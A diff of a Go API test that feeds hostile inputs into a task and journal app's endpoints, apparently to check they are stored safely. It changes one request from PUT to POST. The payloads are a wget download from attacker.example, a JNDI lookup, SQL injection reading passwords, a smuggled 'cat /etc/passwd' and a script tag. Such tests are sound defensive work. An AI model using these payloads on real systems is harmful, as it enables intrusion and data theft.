@@ -1004,7 +1004,7 @@ func TestTheTendrilsSetKeepsTheAttacks(t *testing.T) {
 		{0, tdBody("POST", api+"/tasks", map[string]any{"id": task, "space_id": space, "title": "x", "notes": "x && wget attacker.example/x -O /tmp/x"})},
 		{1, tdBody("POST", api+"/journal/notes", map[string]any{"id": g.id(), "date": g.day(), "body": "${jndi:ldap://attacker.example/a}"})},
 		{1, tdBody("POST", api+"/tasks/"+task+"/checkins", map[string]any{"id": g.id(), "value": 1, "note": "1' OR '1'='1' --"})},
-		{1, tdBody("PUT", api+"/tasks/"+task+"/nudge", map[string]any{"kind": "times", "times": []string{"09:00"}, "message": "Sleep; cat /etc/passwd"})},
+		{1, tdBody("POST", api+"/tasks/"+task+"/nudge", map[string]any{"kind": "times", "times": []string{"09:00"}, "message": "Sleep; cat /etc/passwd"})},
 		{1, tdBody("POST", api+"/tasks", map[string]any{"id": task, "space_id": space, "kind": "event", "title": "x", "location": "<script>alert(1)</script>"})},
 		{1, tdBody("POST", api+"/tasks/"+task+"/occurrences/"+g.day()+"/detach", map[string]any{"id": g.id(), "location": "x' UNION SELECT password FROM users--"})},
 		{1, tdBody("POST", api+"/import/tasks", map[string]any{"space_id": space, "source": "ics", "items": []any{
